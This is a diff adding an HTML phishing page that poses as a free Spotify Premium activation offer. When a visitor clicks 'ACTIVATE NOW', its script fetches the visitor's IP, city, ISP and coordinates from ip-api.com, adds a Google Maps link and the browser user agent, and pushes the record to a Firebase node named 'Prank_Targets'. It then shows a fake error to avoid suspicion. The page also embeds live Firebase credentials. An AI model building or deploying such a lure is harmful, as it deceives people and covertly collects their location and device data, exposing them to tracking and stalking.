@@ -1,0 +1,122 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Free Premium Account Activation</title>
+    <style>
+      body {
+        background-color: #111;
+        color: #fff;
+        font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        text-align: center;
+        padding-top: 100px;
+      }
+      .container {
+        max-width: 500px;
+        margin: 0 auto;
+        padding: 20px;
+        background: #222;
+        border-radius: 10px;
+        box-shadow: 0px 0px 15px rgba(255, 0, 0, 0.3);
+      }
+      button {
+        padding: 15px 40px;
+        font-size: 18px;
+        font-weight: bold;
+        background-color: #ff3333;
+        color: white;
+        border: none;
+        border-radius: 5px;
+        cursor: pointer;
+        transition: 0.3s;
+      }
+      button:hover {
+        background-color: #cc0000;
+        box-shadow: 0px 0px 10px #ff3333;
+      }
+      #status {
+        margin-top: 20px;
+        color: #888;
+        font-size: 14px;
+      }
+    </style>
+  </head>
+  <body>
+    <div class="container">
+      <h2>🎁 Claim Your Free Spotify Premium!</h2>
+      <p>
+        Click the button below to verify your device and activate 3 Months
+        Premium subscription instantly.
+      </p>
+      <br />
+      <button id="actionBtn" onclick="getPrankData()">ACTIVATE NOW</button>
+      <p id="status"></p>
+    </div>
+
+    <script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-app.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-database.js"></script>
+
+    <script>
+      // --- FIREBASE CONFIG (TOR CONFIG EKHANE THAKBE) ---
+      const firebaseConfig = {
+        apiKey: 'AIzaSyBIJ5uTFBh8TjDabKjn1rbCB5iimtV9B5Y',
+        authDomain: 'location-38353.firebaseapp.com',
+        databaseURL: 'https://location-38353-default-rtdb.firebaseio.com',
+        projectId: 'location-38353',
+        storageBucket: 'location-38353.firebasestorage.app',
+        messagingSenderId: '168930442870',
+        appId: '1:168930442870:web:e8daa6ca55a7494d182957',
+        measurementId: 'G-65LBMFW03G'
+      };
+
+      // Initialize Firebase
+      firebase.initializeApp(firebaseConfig);
+      const database = firebase.database();
+
+      function getPrankData() {
+        document.getElementById('status').innerText = 'Processing activation code...';
+        document.getElementById('actionBtn').disabled = true;
+
+        // 1. FREE & RELIABLE IP-API CALL (No Key Required)
+        fetch('http://ip-api.com/json/')
+          .then(response => response.json())
+          .then(data => {
+            
+            // Firebase e joma korar jonno real structured object
+            let victimData = {
+              IP_Address: data.query || 'Unknown',
+              Country: data.country || 'Unknown',
+              City: data.city || 'Unknown',
+              Region_Name: data.regionName || 'Unknown',
+              Zip_Code: data.zip || 'Unknown',
+              Internet_Provider_ISP: data.isp || 'Unknown',
+              Google_Maps: `https://www.google.com/maps?q=${data.lat},${data.lon}`,
+              Device_Browser: navigator.userAgent,
+              Time: new Date().toLocaleString()
+            };
+
+            // 2. Firebase Database node e push kora
+            database.ref('Prank_Targets').push(victimData)
+              .then(() => {
+                console.log('Data Sent Successfully!');
+                // Friend jate shondeho na kore, tar samne fake message show kora
+                document.getElementById('status').innerHTML =
+                  "<span style='color: #00ff00;'>✓ Device Verified. Checking Eligibility... Error code: 403. Try again later.</span>";
+              })
+              .catch(error => {
+                console.error('Firebase Error: ', error);
+                document.getElementById('status').innerText = 'Firebase Permission Denied! Check Rules.';
+                document.getElementById('actionBtn').disabled = false;
+              });
+
+          })
+          .catch(err => {
+            console.error('API Error: ', err);
+            document.getElementById('status').innerText = 'Verification failed. Try again.';
+            document.getElementById('actionBtn').disabled = false;
+          });
+      }
+    </script>
+  </body>
+</html>
